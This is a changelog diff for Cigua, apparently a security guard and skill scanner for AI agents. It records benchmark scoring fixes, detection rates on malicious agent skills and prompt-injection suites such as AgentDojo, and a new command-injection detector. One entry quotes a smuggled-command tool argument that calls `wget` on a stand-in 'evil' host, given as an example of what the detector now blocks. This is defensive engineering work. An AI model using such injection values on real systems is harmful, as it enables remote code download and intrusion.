@@ -17,12 +17,38 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
 - A download that is only read, and the pinned installer of a known tool, no longer fail the gate. `python3 - "$f" <<'PY'` runs the here-document and not the file: it passes when the whole program can be read, imports modules of a short list and holds none of the words that run, write or look up a name, and the file's name is one that no import finds. A `>(` in the pattern of such a program starts nothing. The installer of a tool of the short list that is saved, compared with a SHA-256 written in the text and run stays medium; with any other host, digest or branch it stays high. A row of a table that follows a line is no pipe. New: the file named after the here-document (`python3 - <<'PY' "$f"`) and a second input (`< "$f"`) are seen. In a document, a download that such a program reads is high when the text says to run what is printed. An address behind `curl` that the script redirects, with a function or an alias, is no known installer.
 - **An audit found 11 ways round these mechanisms (171 of its probes failed the gate with the rules of fix round 4 and passed it with these), and one fix round closed them.** Each is a fixture in `testdata/exemptions.txt`, which now holds 514 attacks that must fail the gate. Three mechanisms could not be made safe and are gone, with the three published skills they cleared: a claim that something is not there ("they have no alerts"), items under "Don't:", and a quote behind "never act on". Gene sequences are flagged again for the same reason.
 
+### Fixed (benchmarks counted a detector that was down as a detection, 2026-12-29)
+
+- **`cigua bench guard` scored a call that was blocked because a detector was down as a catch and printed 0 errors.** An answer reached while a detector, an extractor, the policy engine or a state store had failed is now an error, in no count, also on a route that fails open and in a setup step ([errors](docs/bench.md#errors)).
+- **`bench run`, `bench guard` and `bench scan` exit 1 when a sample was not measured.** `--allow-errors` accepts them. The scorecard lists the first ids (`errored`), the table says how many, and `bench list` has an ERRORS column. Older scorecards load as before; an older `cigua` refuses a card that has the new field.
+- `bench scan`: a scored id that rests only on "could not be read" findings above info severity is an error. It counted as a catch or a false alarm.
+- **Correction of figures given earlier for other tools.** On `scanners-models`, modelscan catches 7 of the 32 attacks it could read and could not read 3 (given before as 10 of 35), and picklescan catches 16 of 33 and could not read 2 (given as 18 of 35). The old figures counted files the tool could not read as catches. In the ModelAudit comparison, by the same counting, picklescan catches 15 with 2 not read (given as 17) and ModelAudit 34 with 1 not read (given as 35). The tools did not change, Bench's counting did. Cigua's scanners left no file of the suite unread: 35 of 35, as before. Both scorecards are recorded again ([the upstream wrappers](docs/bench.md#the-upstream-wrappers)).
+- Removed `bench/scorecards/cigua-guard@unversioned.exp.yaml`, a leftover with one sample, which was an error, and no scores.
+- The nightly script scores the remaining suites after such a run and then fails. The AgentDojo harness no longer counts a call held by a failed detector as an attack stopped: the replay ends, a live run excludes and counts the unit and exits 1, and the reconciliation fails on any detector failure.
+
+### Added (wild skill test, set 1 scored, 2026-12-29)
+
+- [bench/reports/2026-12-29-wild-skills-set-1.md](bench/reports/2026-12-29-wild-skills-set-1.md): the skill check frozen at `b5c44b88` scored one time on Datadog's malicious skills. **11 of 69 unseen skills caught (15.9%)**, 5 of 62 of seen campaigns; all 39 skills of one install-this-first campaign are missed.
+- On the same unseen skills Cisco's skill-scanner catches 21 (22 with data flow), agent-audit 18 and SkillSpector 21 at its gate (38 on any high finding): Cigua is behind each.
+- The protocol changed before any scan: Datadog's label confirms a skill in place of a hand check, tests are left out by name, and addresses link campaigns by a fixed rule. The near-copy measure was fixed before the set was fetched.
+- `hack/eval/wildskills/`: `gather.py`, `campaigns/` and `runset.py` (unpack, layout, a run that refuses a machine with a network, findings without their text), with tests.
+
 ### Added (fix round 4 of the skill check is scored, 2026-12-29)
 
 - [bench/reports/2026-12-29-malskillbench-round-4.md](bench/reports/2026-12-29-malskillbench-round-4.md): the skill check frozen at `b5c44b88` (rules SHA-256 `31465823...2cde85`) and scored one time on MalSkillBench's held-out half. **Harm in code: 689 of 975 attacks caught (589 before; Cisco's skill-scanner with data flow 630, agent-audit 773)**; generated attacks 1,071 of 1,620 (66.1%, 971 before); wild attacks 61 of 110, unchanged; safe skills flagged 87 of 1,952 (4.5%, 127 before). It is the fourth look at that half, and weaker evidence than each before it.
 - **The aim of 1 in 100 published skills is missed on two new sets:** 24 of 662 skills from 40 repositories fail the gate (3.6%, 20 false alarms; the rules before fail 25), and 33 of 1,438 skills of SkillHub (2.3%, 17 false alarms; a lower bound, as the set leaves out skills that need an account or a key). The fewer false alarms on the benchmark did not carry over. B667 stays open.
 - A first freeze of the same day was withdrawn after 660 of 7,321 skills had been scanned; its answers were not read ([PROTOCOL.md](hack/eval/malskillbench/PROTOCOL.md)).
 - `hack/eval/malskillbench/skills.py`: `score --no-indicators` measures the rules without the feed; `published` takes several `--seen` outputs and `--seen-table` for the contents of earlier sets; `skillhub` fetches the set of `PROTOCOL-skillhub.md`.
+
+### Changed (a command injection is recognised by its form; coraza-crs 0.11.0, 2026-12-29)
+
+- A value that ends a command line and adds a command is `CG-CODE-001` whatever program it names, also in a tool call, where `{"host": "127.0.0.1; wget http://evil/x"}` passed before: `plugins/coraza-detector/detector/shellform.go` reads separators, substitutions and line breaks in every quoting, under percent codes and string escapes, and names hidden by quotes, `${IFS}`, braces, wildcards or a slice of a variable ([ADR-0090](docs/adr/0090-command-injection-by-form.md)). It replaces the pattern of 0.10.0. Arguments declared as a command or a program, and the text of a file, are not read by it.
+- On 180 published command injection flaws that nothing here had seen, sent as tool calls, the guard blocks 127 of 179 (70.9%, 98 before); on the injection strings of FuzzDB's held-out half 36 of 45 (20 before). The whole FuzzDB half, most of it bare program names, goes from 105 to 116 of 499. On 738 ordinary values with shell characters the new reader reports 5 ([report](bench/reports/2026-12-29-external-suites.md#round-3-command-injection-by-its-form-coraza-crs-0110)).
+- **Behaviour change:** a whole command line in an argument with a neutral name (`value`, `step`) is now blocked. Name the argument `command`, or set `CG-CODE-001` to `flag` for that tool.
+
+### Added (command injection suites)
+
+- Suites `nuclei-cmdi-dev` and `-held` and `arg-values-dev` and `-held`, built by `hack/bench/pinned_files.py` from files pinned one by one; `hack/bench/cmdi_parts.py` cuts FuzzDB's list by the kind of row.
 
 ### Changed (roadmap: flow control has a release bar)
 
